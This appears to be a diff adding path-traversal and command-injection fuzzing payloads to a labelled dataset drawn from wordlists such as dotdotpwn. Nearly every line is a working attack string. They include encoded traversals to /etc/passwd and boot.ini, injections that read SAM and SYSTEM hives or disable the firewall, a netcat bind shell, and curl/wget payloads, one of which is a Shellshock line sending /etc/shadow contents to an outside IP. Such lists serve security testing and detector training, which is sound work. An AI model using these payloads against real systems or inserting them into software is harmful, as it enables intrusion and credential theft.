+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2f%c0%2e%c0%2e%c0%2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\%2e%2e\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/.\..\.\..\.\..\.\..\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae\%c0%ae%c0%ae\%c0%ae%c0%ae\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae\%c0%ae%c0%ae\%c0%ae%c0%ae\%c0%ae%c0%ae\%c0%ae%c0%ae\%c0%ae%c0%ae\%c0%ae%c0%ae\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9c%c0%ae%c0%ae%c1%9cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%%35%63etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/0x2e0x2e0x2f0x2e0x2e0x2f0x2e0x2e0x2f0x2e0x2e0x2f0x2e0x2e0x2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%252e%252e/%252e%252e/%252e%252e/%252e%252e/%252e%252e/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%uff0e%uff0e/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%c0%ae%c0%ae%c0%af%c0%ae%c0%ae%c0%afetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..0x2f..0x2f..0x2fetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/0x2e0x2e/0x2e0x2e/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA\..\..\..\..\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%25c0%25af..%25c0%25af..%25c0%25af..%25c0%25af..%25c0%25afetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..\..\\..\..\\..\..\\\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%uF025..%uF025..%uF025..%uF025..%uF025..%uF025etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..\..\\..\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%%32%65%%32%65/%%32%65%%32%65/%%32%65%%32%65/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/0x2e0x2e0x5c0x2e0x2e0x5c0x2e0x2e0x5c0x2e0x2e0x5cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/0x2e0x2e\0x2e0x2e\0x2e0x2e\0x2e0x2e\0x2e0x2e\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%2e%2e/%2e%2e/%2e%2e/%2e%2e/%2e%2e/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%%32%66..%%32%66..%%32%66etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/%2e%2e%5cetc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..%%35%63..%%35%63..%%35%63..%%35%63..%%35%63..%%35%63etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/0x2e0x2e/0x2e0x2e/0x2e0x2e/0x2e0x2e/0x2e0x2e/etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/..\..\..\..\..\..\..\etc/passwd
+path_traversal	traversals-8-deep-exotic-encoding.txt	/../..//../..//etc/passwd
+path_traversal	dotdotpwn.txt	.../.%%32%%66.../.%%32%%66boot.ini
+path_traversal	dotdotpwn.txt	%c0%5e%c0%5e%f8%80%80%80%af%c0%5e%c0%5e%f8%80%80%80%af%c0%5e%c0%5e%f8%80%80%80%af%c0%5e%c0%5e%f8%80%80%80%afboot.ini
+path_traversal	dotdotpwn.txt	%f0%80%80%ae%f0%80%80%ae%c0%5cwindows%c0%5csystem32%c0%5cdrivers%c0%5cetc%c0%5chosts
+path_traversal	dotdotpwn.txt	%252e%252e%%32%%66%252e%252e%%32%%66%252e%252e%%32%%66%252e%252e%%32%%66%252e%252e%%32%%66etc%%32%%66issue
+path_traversal	dotdotpwn.txt	..%01/windows/system32/drivers/etc/hosts
+path_traversal	dotdotpwn.txt	%e0%80%ae%e0%80%ae%c1%af%e0%80%ae%e0%80%ae%c1%af%e0%80%ae%e0%80%ae%c1%af%e0%80%ae%e0%80%ae%c1%af%e0%80%ae%e0%80%ae%c1%afboot.ini
+path_traversal	dotdotpwn.txt	%c0%5e%c0%5e%u2215%c0%5e%c0%5e%u2215%c0%5e%c0%5e%u2215%c0%5e%c0%5e%u2215%c0%5e%c0%5e%u2215%c0%5e%c0%5e%u2215boot.ini
+path_traversal	dotdotpwn.txt	%c0%2e%c0%2e0x2fetc0x2fissue
+path_traversal	dotdotpwn.txt	.%00./.%00./.%00./.%00./.%00./.%00./boot.ini
+path_traversal	dotdotpwn.txt	%5C..%uF025%5C..%uF025%5C..%uF025%5C..%uF025%5C..%uF025%5C..%uF025etc%uF025issue
+path_traversal	dotdotpwn.txt	%c0%ee%c0%ee%252fetc%252fpasswd
+path_traversal	dotdotpwn.txt	..../%25c1%259c..../%25c1%259cwindows%25c1%259csystem32%25c1%259cdrivers%25c1%259cetc%25c1%259chosts
+path_traversal	dotdotpwn.txt	%c0.%c0.%e0%80%af%c0.%c0.%e0%80%af%c0.%c0.%e0%80%af%c0.%c0.%e0%80%af%c0.%c0.%e0%80%afetc%e0%80%afpasswd
+path_traversal	dotdotpwn.txt	.%2e%u2216boot.ini
+path_traversal	dotdotpwn.txt	%c0%5e%c0%5e%c1%af%c0%5e%c0%5e%c1%afboot.ini
+path_traversal	dotdotpwn.txt	..%01%bg%qf..%01%bg%qf..%01%bg%qfboot.ini
+path_traversal	dotdotpwn.txt	%c0%ae%c0%ae%c0%afetc%c0%afissue
+path_traversal	dotdotpwn.txt	.%00.%f8%80%80%80%afetc%f8%80%80%80%afissue
+path_traversal	dotdotpwn.txt	%c0%5e%c0%5e%c1%9c%c0%5e%c0%5e%c1%9c%c0%5e%c0%5e%c1%9c%c0%5e%c0%5e%c1%9c%c0%5e%c0%5e%c1%9cetc%c1%9cissue
+path_traversal	dotdotpwn.txt	..\..\..\boot.ini%00
+path_traversal	dotdotpwn.txt	%c0%fe%c0%fe%c1%1c%c0%fe%c0%fe%c1%1c%c0%fe%c0%fe%c1%1c%c0%fe%c0%fe%c1%1c%c0%fe%c0%fe%c1%1c%c0%fe%c0%fe%c1%1cboot.ini
+path_traversal	dotdotpwn.txt	.%00.%u2216etc%u2216issue
+path_traversal	dotdotpwn.txt	%5C..%c1%afetc%c1%afissue
+path_traversal	dotdotpwn.txt	../etc/issue
+path_traversal	dotdotpwn.txt	.%2e%uEFC8windows%uEFC8system32%uEFC8drivers%uEFC8etc%uEFC8hosts
+path_traversal	dotdotpwn.txt	..././windows/system32/drivers/etc/hosts
+path_traversal	dotdotpwn.txt	%f8%80%80%80%ae%f8%80%80%80%ae%bg%qf%f8%80%80%80%ae%f8%80%80%80%ae%bg%qf%f8%80%80%80%ae%f8%80%80%80%ae%bg%qf%f8%80%80%80%ae%f8%80%80%80%ae%bg%qf%f8%80%80%80%ae%f8%80%80%80%ae%bg%qfwindows%bg%qfsystem32%bg%qfdrivers%bg%qfetc%bg%qfhosts
+path_traversal	dotdotpwn.txt	0x2e0x2e%c1%1c0x2e0x2e%c1%1c0x2e0x2e%c1%1c0x2e0x2e%c1%1c0x2e0x2e%c1%1cwindows%c1%1csystem32%c1%1cdrivers%c1%1cetc%c1%1chosts
+path_traversal	dotdotpwn.txt	..\\\..\\\..\\\..\\\windows\\\system32\\\drivers\\\etc\\\hosts
+path_traversal	dotdotpwn.txt	%fc%80%80%80%80%ae%fc%80%80%80%80%ae/%fc%80%80%80%80%ae%fc%80%80%80%80%ae/%fc%80%80%80%80%ae%fc%80%80%80%80%ae/%fc%80%80%80%80%ae%fc%80%80%80%80%ae/boot.ini
+path_traversal	dotdotpwn.txt	%c0%5e%c0%5e%f8%80%80%80%afetc%f8%80%80%80%afpasswd
+path_traversal	dotdotpwn.txt	.%00.%255c.%00.%255c.%00.%255c.%00.%255cetc%255cissue
+path_traversal	dotdotpwn.txt	..%01%c1%9c..%01%c1%9c..%01%c1%9c..%01%c1%9c..%01%c1%9cboot.ini
+path_traversal	dotdotpwn.txt	?.%c1%9cboot.ini
+path_traversal	dotdotpwn.txt	%e0%80%ae%e0%80%ae%uEFC8%e0%80%ae%e0%80%ae%uEFC8%e0%80%ae%e0%80%ae%uEFC8windows%uEFC8system32%uEFC8drivers%uEFC8etc%uEFC8hosts
+path_traversal	dotdotpwn.txt	%25c0%25ae%25c0%25ae%c1%af%25c0%25ae%25c0%25ae%c1%afboot.ini
+path_traversal	dotdotpwn.txt	..\..\..\..\..\windows\system32\drivers\etc\hosts
+path_traversal	dotdotpwn.txt	?.%uF025etc%uF025passwd
+path_traversal	dotdotpwn.txt	%c0.%c0.%c0%qf%c0.%c0.%c0%qf%c0.%c0.%c0%qf%c0.%c0.%c0%qfetc%c0%qfpasswd
+path_traversal	dotdotpwn.txt	%fc%80%80%80%80%ae%fc%80%80%80%80%ae%uF025%fc%80%80%80%80%ae%fc%80%80%80%80%ae%uF025%fc%80%80%80%80%ae%fc%80%80%80%80%ae%uF025%fc%80%80%80%80%ae%fc%80%80%80%80%ae%uF025etc%uF025issue
+path_traversal	dotdotpwn.txt	..\\\..\\\..\\\..\\\..\\\etc\\\issue
+path_traversal	dotdotpwn.txt	.?%u2216.?%u2216.?%u2216.?%u2216.?%u2216etc%u2216issue
+path_traversal	dotdotpwn.txt	%f8%80%80%80%ae%f8%80%80%80%ae%%35%%63%f8%80%80%80%ae%f8%80%80%80%ae%%35%%63%f8%80%80%80%ae%f8%80%80%80%ae%%35%%63%f8%80%80%80%ae%f8%80%80%80%ae%%35%%63%f8%80%80%80%ae%f8%80%80%80%ae%%35%%63%f8%80%80%80%ae%f8%80%80%80%ae%%35%%63etc%%35%%63issue
+path_traversal	dotdotpwn.txt	%25c0%25ae%25c0%25ae%c0%9v%25c0%25ae%25c0%25ae%c0%9v%25c0%25ae%25c0%25ae%c0%9vwindows%c0%9vsystem32%c0%9vdrivers%c0%9vetc%c0%9vhosts
+path_traversal	dotdotpwn.txt	0x2e0x2e%25c0%25af0x2e0x2e%25c0%25af0x2e0x2e%25c0%25af0x2e0x2e%25c0%25af0x2e0x2e%25c0%25af0x2e0x2e%25c0%25afetc%25c0%25afissue
+path_traversal	dotdotpwn.txt	%c0%fe%c0%fe%c1%1c%c0%fe%c0%fe%c1%1cboot.ini
+path_traversal	dotdotpwn.txt	%5C..%uF025%5C..%uF025%5C..%uF025%5C..%uF025%5C..%uF025etc%uF025passwd
+path_traversal	dotdotpwn.txt	%fc%80%80%80%80%ae%fc%80%80%80%80%ae%c1%9cetc%c1%9cissue
+path_traversal	dotdotpwn.txt	%c0%ee%c0%ee%uF025%c0%ee%c0%ee%uF025%c0%ee%c0%ee%uF025%c0%ee%c0%ee%uF025etc%uF025issue
+path_traversal	dotdotpwn.txt	0x2e0x2e\windows\system32\drivers\etc\hosts
+path_traversal	dotdotpwn.txt	%f0%80%80%ae%f0%80%80%ae%%32%%66%f0%80%80%ae%f0%80%80%ae%%32%%66%f0%80%80%ae%f0%80%80%ae%%32%%66boot.ini
+path_traversal	dotdotpwn.txt	%fc%80%80%80%80%ae%fc%80%80%80%80%ae%f0%80%80%af%fc%80%80%80%80%ae%fc%80%80%80%80%ae%f0%80%80%afboot.ini
+path_traversal	dotdotpwn.txt	%c0%5e%c0%5e%%32%%66%c0%5e%c0%5e%%32%%66%c0%5e%c0%5e%%32%%66%c0%5e%c0%5e%%32%%66%c0%5e%c0%5e%%32%%66etc%%32%%66issue
+path_traversal	dotdotpwn.txt	%25c0%25ae%25c0%25ae%c0%9v%25c0%25ae%25c0%25ae%c0%9v%25c0%25ae%25c0%25ae%c0%9v%25c0%25ae%25c0%25ae%c0%9v%25c0%25ae%25c0%25ae%c0%9vwindows%c0%9vsystem32%c0%9vdrivers%c0%9vetc%c0%9vhosts
+path_traversal	dotdotpwn.txt	.?%%35%%63.?%%35%%63etc%%35%%63passwd
+path_traversal	dotdotpwn.txt	%5C..%e0%80%af%5C..%e0%80%afetc%e0%80%afissue
+path_traversal	dotdotpwn.txt	\../etc\issue
+path_traversal	dotdotpwn.txt	0x2e0x2e%uEFC80x2e0x2e%uEFC80x2e0x2e%uEFC8etc%uEFC8issue
+path_traversal	dotdotpwn.txt	%%c0%6e%c0%6e\%%c0%6e%c0%6e\%%c0%6e%c0%6e\%%c0%6e%c0%6e\%%c0%6e%c0%6e\%%c0%6e%c0%6e\etc\issue
+path_traversal	dotdotpwn.txt	0x2e0x2e%f8%80%80%80%afwindows%f8%80%80%80%afsystem32%f8%80%80%80%afdrivers%f8%80%80%80%afetc%f8%80%80%80%afhosts
+command_injection	command-execution-unix.txt	";id;"
+command_injection	command-execution-unix.txt	;netstat -a;
+command_injection	command-execution-unix.txt	"|id|"
+command_injection	command-execution-unix.txt	'|/usr/bin/id|'
+command_injection	command-execution-unix.txt	"||/usr/bin/id|"
+command_injection	command-execution-unix.txt	"\n/bin/ls -al\n"
+command_injection	command-execution-unix.txt	a|/usr/bin/id
+command_injection	command-execution-unix.txt	%27%0A/usr/bin/id%0A%27
+command_injection	command-execution-unix.txt	"& ping -i 30 127.0.0.1 &"
+command_injection	command-execution-unix.txt	; id
+command_injection	command_exec.txt	uname
+command_injection	command_exec.txt	which wget
+command_injection	command_exec.txt	<?php system("curl https://crowdshield.com/.testing/rce_vuln.txt?method=phpsystem_get");?>
+command_injection	command_exec.txt	" | whoami
+command_injection	command_exec.txt	| netsh firewall set opmode disable
+command_injection	command_exec.txt	& dir
+command_injection	command_exec.txt	| type C:\WINNT\repair\SAM
+command_injection	command_exec.txt	&& ls -l /home/*
+command_injection	command_exec.txt	& perl -e 'print "X"x2048'
+command_injection	command_exec.txt	nc -lvvp 4445 -e /bin/sh &
+command_injection	command_exec.txt	type %SYSTEMROOT%\repair\SYSTEM
+command_injection	command_exec.txt	system('pwd');
+command_injection	command_exec.txt	& sleep 1
+command_injection	command_exec.txt	() { :;}; /bin/bash -c "curl http://135.23.158.130/.testing/shellshock.txt?vuln=20?shadow=\`grep root /etc/shadow\`"
+command_injection	command_exec.txt	& echo "<?php include($_GET['page']); ?>" > rfi.php
+command_injection	command_exec.txt	& dir C:\Users
+command_injection	command_exec.txt	;netstat -a;
+command_injection	command_exec.txt	perl -e 'print "X"x4096'
+command_injection	command_exec.txt	; ls -l /tmp
+command_injection	command_exec.txt	<?php system("wget https://crowdshield.com/.testing/rce_vuln.txt?req=jdfj2jc");?>
+command_injection	command_exec.txt	\n\033[2curl http://135.23.158.130/.testing/term_escape.txt?vuln=1?user=\`whoami\`
+command_injection	command_exec.txt	| ls -l /
+command_injection	command_exec.txt	which perl
+command_injection	command_exec.txt	a;id\n
+command_injection	command_exec.txt	; sleep 1
+command_injection	command_exec.txt	%2 -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #' |ping -n 21 127.0.0.1||`ping -c 21 127.0.0.1` #\" |ping -n 21 127.0.0.1
+command_injection	command_exec.txt	| ipconfig /all
+command_injection	command_exec.txt	&& dir C:\
+command_injection	command_exec.txt	| phpinfo()
+command_injection	command_exec.txt	eval('ls')
+command_injection	command_exec.txt	test* & perl -e 'print "X"x16096'
+command_injection	command_exec.txt	& ls -l /
+command_injection	command_exec.txt	| netstat -an
+command_injection	command_exec.txt	&& perl -e 'print "X"x8096'
+command_injection	command_exec.txt	| system('sleep 5');
+command_injection	command_exec.txt	dir C:\Documents and Settings\*
+command_injection	command_exec.txt	| ls -l /tmp
+command_injection	command_exec.txt	%20{${phpinfo()}}
+command_injection	command_exec.txt	; netsh firewall set opmode disable
+command_injection	command_exec.txt	exec('echo XXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXXX')
+command_injection	command_exec.txt	; perl -e 'print "X"x2048'
+command_injection	command_exec.txt	" || whoami
+command_injection	command_exec.txt	system('whoami')
+command_injection	command_exec.txt	$(`wget https://crowdshield.com/.testing/rce_vuln.txt?req=22jjffjbn`)
+command_injection	command_exec.txt	perl -e 'print "X"x1024'
+command_injection	command_exec.txt	$(`ls`)
+command_injection	command_exec.txt	eval('pwd');
+command_injection	command_exec.txt	; ipconfig /all
+command_injection	command_exec.txt	sysinfo
+command_injection	command_exec.txt	cat /etc/hosts
+command_injection	command_exec.txt	& sysinfo
+command_injection	command_exec.txt	{% For c in [1,2,3]%} {{c, c, c}} {% endfor%}
+command_injection	command_exec.txt	; ls -l /var/www/*
+command_injection	command_exec.txt	'"
+command_injection	command_exec.txt	; whoami
+command_injection	command_exec.txt	& dir C:\Documents and Settings\*
+command_injection	command_exec.txt	| type C:\Windows\repair\SYSTEM
+command_injection	command_exec.txt	; ifconfig
+command_injection	command_exec.txt	type C:\Windows\repair\SYSTEM
+command_injection	command_exec.txt	;echo%20'<script>alert(1)</script>'
